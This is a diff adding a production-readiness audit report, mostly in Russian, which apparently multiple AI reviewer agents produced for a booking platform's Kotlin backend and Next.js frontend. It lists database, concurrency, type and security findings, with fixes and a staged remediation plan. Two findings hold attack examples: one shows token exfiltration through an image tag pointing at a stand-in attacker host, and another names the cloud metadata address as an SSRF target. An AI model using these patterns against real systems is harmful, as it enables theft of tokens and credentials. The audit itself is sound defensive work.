@@ -1,0 +1,330 @@
+# Production-Readiness Audit — 2026-05-21
+
+5 параллельных агентов: kotlin-reviewer, security-reviewer (×2 — backend и frontend), database-reviewer, typescript-reviewer. Цель — найти баги и риски качества уровня prod hire-an-external-consultant.
+
+## Статистика
+
+| Репо | BLOCKER | HIGH | MED | LOW |
+|---|---|---|---|---|
+| Qleex (Kotlin) | 0 | 5 | 7 | 3 |
+| Qleex (security) | 0 | 3 | 5 | 4 |
+| Qleex (DB/SQL) | 3 | 4 | 6 | 2 |
+| qleex-web (TS) | 2 | 9 | 12 | 3 |
+| qleex-web (security) | 0 | 3 | 4 | 3 |
+| **ИТОГО** | **5** | **24** | **34** | **15** |
+
+---
+
+# QLEEX BACKEND
+
+## BLOCKERS (DB)
+
+### [BLOCKER-B1] `notification_email_engagement` без retention — таблица растёт бесконечно
+- **File**: `notifications/engagement/EmailEngagement.kt:74`, `EmailEngagementService.kt`
+- `EmailEngagementRepository.deleteOlderThan` реализован, но **никто не вызывает**. V38 комментирует 90 дней, scheduler не подключён. Поля содержат `userId`, `userAgentShort`, `countryCode` — ПДн 152-ФЗ.
+- **Fix**: создать `EmailEngagementRetentionPolicy : RetentionPolicy`, `@Component`, чтобы `RetentionScheduler` подобрал через `List<RetentionPolicy>`.
+
+### [BLOCKER-B2] `notification_deliveries` scrub без поддерживающего индекса
+- **File**: `NotificationDeliveryRepository.kt:99-114` (в коде есть TODO scaling note строка 91)
+- Ночной `UPDATE WHERE status='SENT' AND sentAt < cutoff` делает Seq Scan + row-locks на десятки секунд. При >100k строк блокирует retry-processor.
+- **Fix**:
+```sql
+CREATE INDEX IF NOT EXISTS idx_notification_deliveries_sent_at_scrub
+  ON notification_deliveries (sent_at)
+  WHERE status='SENT' AND sent_at IS NOT NULL;
+CREATE INDEX IF NOT EXISTS idx_notification_deliveries_failed_at_scrub
+  ON notification_deliveries (failed_at)
+  WHERE status='FAILED' AND failed_at IS NOT NULL;
+```
+
+### [BLOCKER-B3] `bookings.service_price_snapshot_kopecks` остался `INTEGER` — V21 пропустил эту колонку
+- **File**: V21, V1 schema dump
+- Entity объявлен `Long`, БД хранит `INT`. При цене услуги >21 475 ₽ — overflow или ArithmeticException.
+- **Fix**: `ALTER TABLE bookings ALTER COLUMN service_price_snapshot_kopecks TYPE BIGINT;`
+
+## HIGH (Kotlin / Spring)
+
+### [B4] `OutboxProcessingService` — внешние SES/Postbox вызовы внутри одной `@Transactional` с 100 row-locks
+- **File**: `common/outbox/OutboxProcessingService.kt:30`
+- 100 row-locks × 1s/email = 100s c открытым connection. SES timeout откатывает всё → 100 повторных доставок.
+- **Fix**: per-event `TransactionTemplate(REQUIRES_NEW)` как в `NotificationDeliveryRetryProcessor`. Внешний вызов вне транзакции.
+
+### [B5] `AutoBookingLifecycleScheduler` — N+1 + `LazyInitializationException` риск
+- **File**: `bot/AutoBookingLifecycleScheduler.kt:105`; 6 запросов в `BookingRepository`
+- `findByStatusAndEndsAtBefore` без `JOIN FETCH` → 500 бронирований × 5 lazy join = 2500+ запросов/тик. Self-invocation `markBookingNoShow` не получает AOP proxy.
+- **Fix**: `JOIN FETCH b.master JOIN FETCH b.master.user JOIN FETCH b.client JOIN FETCH b.service LEFT JOIN FETCH b.serviceItems`. Вынести `markBookingNoShow` в отдельный bean.
+
+### [B6] `TipCommandService` — Int overflow при дорогих услугах
+- **File**: `bookings/TipCommandService.kt:51`
+- `(booking.servicePriceSnapshotKopecks / 100).toInt()` для услуг >21 475 ₽ → отрицательный `maxTip` → клиент может ввести любые чаевые.
+- **Fix**: `val bookingPriceRubles: Long = booking.servicePriceSnapshotKopecks / 100; minOf(TIP_MAX_RUBLES.toLong(), bookingPriceRubles)`.
+
+### [B7] `ConsentService.mergeOnLogin` + `AnalyticsEventService.trackEvents` — `@Async` без bounded executor
+- **File**: `consent/ConsentService.kt:85`, `analytics/AnalyticsEventService.kt`
+- При `spring.threads.virtual.enabled=true` default executor = unbounded virtual-thread pool → тысячи виртуальных потоков конкурируют за HikariCP (10 соединений).
+- **Fix**: `@Async("auditExecutor")` (уже существует с bounded queue + CALLER_RUNS).
+
+### [B8] `BookingEmailSmsNotificationHandler.calculateNextRetry` — `Instant.now()` без `Clock`
+- **File**: `notifications/handler/BookingEmailSmsNotificationHandler.kt:758`; `NotificationDeliveryRetryProcessor.kt:57,157,177,209,228`
+- Companion object + retry processor пропустили clock-injection. Нарушает заявленный инвариант проекта.
+- **Fix**: передавать `Clock` явно; в processor — `private val clock: Clock` в конструктор.
+
+## HIGH (DB)
+
+### [B9] `DataExportCollector` — unbounded `findAllBy*` на bookings
+- **File**: `users/DataExportCollector.kt:100,167`; `BookingRepository.kt:65,69`
+- Активный клиент = 500-2000 записей со всеми lazy ассоциациями → OOM на GDPR batch.
+- **Fix**: pageable iteration через `findAllByClientIdOrderByStartsAtDescIdDesc(userId, PageRequest.of(page, 200))`.
+
+### [B10] `PaymentRepository` — 5 unbounded `List<Payment>` в scheduler-путях
+- **File**: `payments/PaymentRepository.kt:28,45,60,62,83`
+- `findAuthorizedExpiringBefore`, `findPendingOlderThan`, `findCreatingOlderThan`, `findCapturedDepositsWithoutPayout`, `findDepositsByMasterAndPeriod` — нет `Pageable`. При degrade T-Bank → tick scheduler читает тысячи строк.
+- **Fix**: добавить `Pageable` + `LIMIT`. Для scheduler-путей — batched iteration как в `OutboxRepository.findUnprocessedForUpdate LIMIT 100`.
+
+### [B11] `bookings.completedAt` — нет индекса для `findNeedingAftercare`
+- **File**: `BookingRepository.kt:519-530`
+- Seq Scan на каждый тик aftercare-scheduler.
+- **Fix**:
+```sql
+CREATE INDEX IF NOT EXISTS idx_bookings_aftercare
+  ON bookings (completed_at)
+  WHERE completed_at IS NOT NULL AND aftercare_sent_at IS NULL;
+```
+
+### [B12] `notification_deliveries.outbox_event_id` — `ON DELETE CASCADE` на nullable FK
+- **File**: V27, V55
+- `OutboxRetentionPolicy` удаляет outbox → каскадом удаляются delivery-строки → Postbox bounce webhook не находит delivery → повторная отправка на заблокированный адрес.
+- **Fix**: `DROP CONSTRAINT … ADD CONSTRAINT … ON DELETE SET NULL` (V55 уже сделал колонку nullable).
+
+## HIGH (Security)
+
+### [B13] SSRF через JWKS URI при OAuth (latent)
+- **File**: `auth/oauth/GoogleOAuthService.kt:33`, `AppleOAuthService.kt:32`
+- `jwksUri` без валидации схемы/хоста. При misconfig — `http://169.254.169.254/...` отдаёт IMDS токены SA.
+- **Fix**: в `OAuthProperties.ProviderProperties.init` — `require(uri.scheme == "https") && !isPrivateHost(uri.host)`.
+
+### [B14] Email-кампании: `allowedImageHosts` пуст в staging → tracking-pixel exfil
+- **File**: `notifications/campaigns/CampaignBodySanitizer.kt:74-75`, `EmailCampaignsProperties.kt:92`
+- Дефолт `emptyList()` = "принять любой img src". Код сам документирует это как угрозу.
+- **Fix**: `@PostConstruct` валидация — если `enabled=true` && hosts пуст && не local/e2e → fail-fast `IllegalStateException`. Установить hosts в staging Lockbox.
+
+### [B15] `POST /api/v1/public/email/revert` — без rate limit (только default 100/min)
+- **File**: `notifications/email/EmailManagementController.kt:261`
+- При компромате почты — массовый перебор revert-токенов; либо DoS.
+- **Fix**: `RateLimitFilter.resolveCategory`: `"/api/v1/public/email/revert" → "email_revert"` лимит 5/час.
+
+## MED — Kotlin
+
+| # | Файл | Что |
+|---|---|---|
+| M1 | `GiftCardDto`, `GiftCardCheckResultDto` | `amount/balance: Int` (рубли) — нарушает money-Long инвариант, ловушка при росте лимита |
+| M2 | `BookingPromoDto.discountRubles`, `BookingReadEnrichmentService:157` | `discountRubles: Int` (рубли) — переполнение при крупных промо |
+| M3 | `ReceiptLineDto.amount: Int` (`bookings/dto/BookingDto.kt:243`) | Чек со сломанной суммой → ФНС риск |
+| M4 | `BookingMasterServiceDto.price: Int`, `AnyMasterSlotDto.price: Int` | Услуги high-end (свадебный стилист) выпадают из API с минусом |
+| M5 | `OutboxProcessingService:58` — один handler throw ломает batch | Двойная доставка email/SMS при transient ошибке одного из handlers |
+| M6 | `AnalyticsEventService.storeEvents` — `Instant.now()` без Clock | Нарушение testability инварианта |
+| M7 | `ConsentService.mergeOnLogin` — `catch (e: Exception)` | Проглатывает TransactionException → потеря consent при DB-проблемах, 152-ФЗ |
+
+## MED — Security/DB
+
+| # | Файл | Что |
+|---|---|---|
+| M8 | OAuth audience: `azp` не проверяется (`GoogleOAuthService.kt:70-73`) | RFC 7519 §4.1.3 — best-practice gap |
+| M9 | `SalonAnalyticsQueries.kt:259-274` — `AT TIME ZONE ?4` без allowlist | Низкий риск SQL-инъекции; добавить `safeZoneId()` |
+| M10 | `POST /api/v1/public/events` — analytics без отдельной rate-limit категории | Засорение `analytics_events`; добавить `@Size(max=50)` на `events` |
+| M11 | Presigned URL — нет проверки magic bytes до confirm attach (`storage/UploadController.kt:47-85`) | Polyglot-image, XSS через SVG |
+| M12 | `EmailAdHocSendController` — `model: Map<String, Any?>` без depth-limit | DoS через deeply-nested JSON (требует ADMIN) |
+| M13 | `notification_deliveries.retryable` — нет partial индекса с `attempts < max_attempts` | При накоплении exhausted строк — лишнее чтение |
+| M14 | `bookings` — 3× `List<Booking>` без Pageable в CRM (`findCompletedByClient*`, `findFutureInRange`) | Heap pressure при активных клиентах |
+| M15 | `master_services`, `booking_services` — проверить Kotlin entity `priceKopecks: Long` | V21 расширил БД, но entity мог остаться Int |
+| M16 | `notification_category_opt_outs` — нет `UNIQUE(user_id, category)` | Дубли строк, потенциальный deadlock |
+| M17 | `audit_events` — `findTamperedEvents` полный window scan | KDoc уже отмечает риск при >5M строк |
+| M18 | `bookings.findRebookCandidates` (OFFSET-версия) — мёртвый код | Опасный паттерн, должен быть удалён |
+| M19 | HTML-страницы revert/confirm без targeted CSP (`EmailManagementController.kt:363-399`) | Architectural gap (HTML в JSON API) |
+
+## LOW
+
+| # | Что |
+|---|---|
+| L1 | `NotificationDeliveryRetryProcessor` — `Clock` не инжектирован вообще |
+| L2 | `PromoCodeService.validate` — TOCTOU vs `applyToBooking` (UX bug, не security) |
+| L3 | `BookingEmailSmsNotificationHandler` — email send внутри outbox-транзакции |
+| L4 | T-Bank webhook IP allowlist — только метрика, нет alert |
+| L5 | `POST /auth/email/verify` — Turnstile не требуется (5-attempt cap защищает) |
+| L6 | PII в `analytics_events.properties` через SEARCH-query |
+| L7 | `alert_incidents.acknowledged_by` — FK без индекса + RESTRICT |
+| L8 | `subscriptions` остался в V1 schema dump (после V24 DROP) |
+| L9 | `AuthController.telegramLoginService` — `@Autowired(required=false)` создаёт мёртвые row-ы при misconfig |
+
+---
+
+# QLEEX-WEB
+
+## BLOCKERS
+
+### [F1] `Providers.tsx` — floating promise `refreshSession().then(...)` без `.catch()`
+- **File**: `src/components/layout/Providers.tsx:44`
+- Любой throw до try в `refreshSession` = unhandled rejection в корневом провайдере → пользователь видит мёртвое auth-состояние без fallback. Sentry тоже не репортит (см. F9).
+- **Fix**: `.catch(() => useAuthStore.getState().logout())`.
+
+### [F2] `useCreateSalonMasterTimeBlock` вызывается, результат отброшен — фича сломана
+- **File**: `src/app/master/salon/[id]/page.tsx:171`
+- Возвращаемые `mutate`, `isPending`, `isError` не сохранены → UI не может вызвать mutation. `TimeBlockSheet` присутствует, но не работает.
+- **Fix**: `const createTimeBlock = useCreateSalonMasterTimeBlock(smId)` → передать `createTimeBlock.mutate` в `TimeBlockSheet`.
+
+## HIGH (TypeScript)
+
+### [F3] React Query cache не изолирован по userId → PII leak между пользователями
+- **File**: `src/hooks/useBookings.ts:16`, `useDevices.ts:9`, `useNotifications.ts`
+- `BOOKINGS_KEY = ['bookings']` без userId → switch accounts на shared device → юзер B видит данные A до refetch.
+- **Fix**: `BOOKINGS_KEY = (userId: string) => ['bookings', userId] as const` OR `queryClient.resetQueries()` при смене userId.
+
+### [F4] `calendarDays`/`blockFrom`/`blockTo` с empty deps — протухают при смене суток
+- **File**: `src/app/master/salon/[id]/page.tsx:115,168,169`
+- Мастер открыл страницу в 23:59 — весь следующий день видит вчерашний диапазон. Может принять запись поверх time-block.
+- **Fix**: `useToday()` в deps, либо refresh при focus.
+
+### [F5] `new Date()` в render body клиентского компонента → SSR/CSR mismatch
+- **File**: `src/components/shared/FavoriteMasterCard.tsx:27,35,135,237,247`, `app/notifications/page.tsx:16`, `app/master/notifications/page.tsx:16`
+- Hydration error → React откатывается к client render → flash контента.
+- **Fix**: `useToday()` (уже есть в проекте), либо `useMemo(() => ..., [])` внутри компонента.
+
+### [F6] DaData proxy — нет timeout на upstream fetch
+- **File**: `src/app/api/dadata/route.ts:187,222`
+- При падении DaData запросы зависают до Node TCP-timeout (~2 min) → блокировка Worker thread → wipe connection pool.
+- **Fix**: `signal: AbortSignal.timeout(3_000)` в оба `fetch`.
+
+### [F7] Unsafe cast `as TicketSource` от URL param без валидации
+- **File**: `src/app/tickets/new/page.tsx:18`
+- `searchParams.get('source')` — произвольная строка → state машина тикетов может сломаться.
+- **Fix**: allowlist `new Set<TicketSource>([...]).has(rawSource)` перед cast.
+
+### [F8] `booking as Record<string, unknown>` workaround вместо проправильного типа
+- **File**: `src/components/master/calendar/CalendarSalonWeekView.tsx:446`
+- `salonMasterId` отсутствует в типе → API rename = молчаливая регрессия в calendar coloring.
+- **Fix**: добавить `salonMasterId?: string | null` в `Booking` через OpenAPI regen.
+
+### [F9] `ErrorBoundary` не вызывает `Sentry.captureException` — ошибки невидимы в prod
+- **File**: `src/components/shared/ErrorBoundary.tsx:28-34`, `src/app/error.tsx:10-12`
+- `componentDidCatch` → `track('error_boundary', ...)` (analytics, не error-tracking). В prod `console.error` подавлен.
+- **Fix**: `Sentry.captureException(error, { extra: info })`.
+
+### [F10] `.data!` non-null assertion в ~57 местах — runtime crash при `success:false`
+- **File**: `src/app/admin/email-campaigns/[id]/page.tsx:77` и ~56 других
+- `ApiResponse<T>` имеет `success/data?/message?/error?`. При `success:false` `data` = undefined → `!` маскирует → последующий код падает.
+- **Fix**: axios interceptor который throw'ит на `success:false`, либо `if (!r.data.data) throw new Error(r.data.message ?? 'No data')`.
+
+## HIGH (Security)
+
+### [F11] Turnstile CAPTCHA отсутствует на Admin/Support/Master auth pages
+- **File**: `src/features/auth/AdminAuthPage.tsx:84,86,105,107`, `SupportAuthPage.tsx:82,84,103,105`, `MasterAuthPage.tsx:96,98,263,264`
+- Client `/app/auth/page.tsx` блокирует кнопку до Turnstile, staff-страницы — нет. Бэкенд принимает `X-Turnstile-Token` опционально. → бомбардировка staff OTP (SMS/email flood).
+- **Fix**: импортировать `TurnstileWidget`, action=`STAFF_LOGIN`/`STAFF_EMAIL_OTP_REQUEST`, передавать token, блокировать button.
+
+### [F12] CSP `img-src 'https:'` — wildcard для любого HTTPS
+- **File**: `src/middleware.ts:86`
+- В сочетании с любым XSS-sink (даже reflected) — exfil токенов через `<img src="https://attacker.com/?data=...">`.
+- **Fix**: явный allowlist — `'self' data: blob: https://storage.yandexcloud.net https://cdn.qleex.com https://lh3.googleusercontent.com` (точный список зависит от источников).
+
+### [F13] `src/lib/server/bff-security.ts` не имеет `import 'server-only'`
+- **File**: `src/lib/server/bff-security.ts:1`
+- Все соседние server-файлы защищены, этот — нет. Случайный импорт в client → `API_INTERNAL_URL` уходит в bundle.
+- **Fix**: добавить `import 'server-only'` первой строкой.
+
+## MED — TypeScript
+
+| # | Файл | Что |
+|---|---|---|
+| F14 | `DemographicsStep.tsx:34`, `BookingStepDate.tsx:42` | `useMemo(() => new Date(), [])` — SSR mismatch + stale date |
+| F15 | `RescheduleSheet.tsx:171`, `VacationSection.tsx:88` | `min={todayISO()}` напрямую в JSX → timezone off-by-one |
+| F16 | `useOnboardingCelebration.ts:17` | `shouldCelebrate` в `useMemo` без lazy init → SSR shows nothing, client shows modal |
+| F17 | `email-campaigns/[id]/page.tsx:300` | `key={i}` на реальных preview data |
+| F18 | `AvatarUpload.tsx:86`, `ImageUpload.tsx:87` | `<img>` без `loading="lazy"`, без `URL.revokeObjectURL` cleanup |
+| F19 | `AvatarUpload.tsx:48`, `ImageUpload.tsx:31` | `e.target?.result as string` без typeof check |
+| F20 | `/admin/`, `/profile/`, `/auth/` route groups | Нет своих `error.tsx` → admin errors прыгают в корневой generic UX |
+| F21 | `salon/[id]/page.tsx:126,133`, `schedule/page.tsx:133,156` | `'DAY_OFF' as ScheduleExceptionType` — лишний cast (literal union сам себя проверяет) |
+| F22 | `app/master/profile/page.tsx:371` | `NEXT_PUBLIC_API_URL` в `<Image src>` → прямой fetch из браузера в обход BFF |
+| F23 | `tsconfig.json` | Нет `noUncheckedIndexedAccess` + `exactOptionalPropertyTypes` (не в `strict`) |
+
+## MED — Security
+
+| # | Файл | Что |
+|---|---|---|
+| F24 | `next.config.ts:56`, `middleware.ts:56` | Sentry не получает nonce → или блокируется, или strict-dynamic пропускает по trust |
+| F25 | `bff-security.ts:30` `sameOrigin()` | `if (!origin) return false` ломает запросы без Origin (server-to-server, navigation) |
+| F26 | `bff-security.ts:52-55` | XFF leftmost trustworthy только за CF/Nginx; staging/dev = spoofing → rate-limit bypass |
+| F27 | `lib/routes.ts:479` | `support.qleex.com` в `dev-passthrough` — нет policy, denyRules, allowlist |
+
+## LOW
+
+| # | Что |
+|---|---|
+| F28 | `marketing-sinks.ts:27-33` — динамический GA4 script через `createElement` без nonce; следует переключить на `next/script` |
+| F29 | `/api/runtime-config` — `Cache-Control: public, max-age=60` → может попасть в shared CDN |
+| F30 | `console.warn` в server paths (redis, rate-limit, dadata) — следует унифицировать в structured logger |
+
+---
+
+# Кросс-репо паттерны (повторяющиеся темы)
+
+1. **Money is Long, never Int** — закрыто на 95%, но в коде DTO осталось ~5 промахов (TipCommandService, GiftCardDto, BookingPromoDto, ReceiptLineDto, BookingMasterServiceDto, AnyMasterSlotDto) + БД-колонка `service_price_snapshot_kopecks` забыта в V21. Это **одна сводная задача**.
+2. **Clock injection** — 3 файла backend (`BookingEmailSmsNotificationHandler.companion`, `NotificationDeliveryRetryProcessor`, `AnalyticsEventService`) пропустили инвариант проекта.
+3. **`@Async` без bounded executor + virtual threads** — backend (ConsentService, AnalyticsEventService) использует default executor вместо `auditExecutor`.
+4. **Unbounded `List<X>` без Pageable** — повторяется в Payment/Booking schedulers + DataExportCollector. Одна сводная.
+5. **Дата/время в render body** — повторяется в ~7 frontend файлах. Сводная задача на `useToday`.
+6. **SSR/CSR hydration mismatches** — следствие пункта 5.
+7. **Missing indexes на frequently-queried колонках** — `notification_deliveries.sent_at`, `bookings.completed_at`, ещё мелочи. Можно собрать в V57.
+8. **Retention scheduler не подключён к EmailEngagement** — повторение паттерна "не gate retention" из MEMORY.md.
+
+---
+
+# Что НЕ найдено (проверено и чисто)
+
+- SQL-инъекции через JPQL/native queries
+- Hardcoded secrets / .env in code
+- XSS через `dangerouslySetInnerHTML` (убран ранее)
+- Open redirect в `returnTo` (sanitizer корректен)
+- Cookie flags (httpOnly/secure/sameSite — все ок)
+- PII в Sentry (scrubSentryEvent работает)
+- BFF same-origin + SameSite=Strict (двойная защита есть)
+- CSRF на BFF routes
+- Service Worker auth caching (исключает /api/*)
+
+---
+
+# Рекомендация к плану фиксов
+
+Логические группы для plan mode (предложение к обсуждению):
+
+1. **WAVE-A — BLOCKERS (1 PR на репо, в одну сессию)**
+   - B1+B2+B3 в V57 миграцию + EmailEngagementRetentionPolicy
+   - F1+F2 — 2 точечных фикса
+
+2. **WAVE-B — HIGH backend (1 PR)**
+   - B4 OutboxProcessingService REQUIRES_NEW
+   - B5 N+1 JOIN FETCH + bean extraction
+   - B7 @Async executor
+   - B8 Clock injection sweep
+   - B13 SSRF OAuth allowlist
+   - B14 allowedImageHosts fail-fast
+   - B15 rate-limit revert
+
+3. **WAVE-C — HIGH frontend (1 PR)**
+   - F3 query cache userId scope
+   - F4 useToday в calendarDays
+   - F5 new Date sweep (FavoriteMasterCard + notifications)
+   - F6 DaData timeout
+   - F9 Sentry в ErrorBoundary
+   - F11 Turnstile staff auth
+   - F12 CSP img-src allowlist
+   - F13 server-only в bff-security
+
+4. **WAVE-D — Money Long sweep (cross-repo, 1 PR на репо)**
+   - B6+M1+M2+M3+M4 + B3 (если ещё не в V57) + OpenAPI regen + frontend types
+
+5. **WAVE-E — Unbounded queries + indexes (1 PR backend + V57 если ещё открыто)**
+   - B9, B10, B11, M14
+
+6. **WAVE-F — MED по списку, разделить на маленькие коммиты**
+
+LOW — отдельный backlog, не блокирует launch.
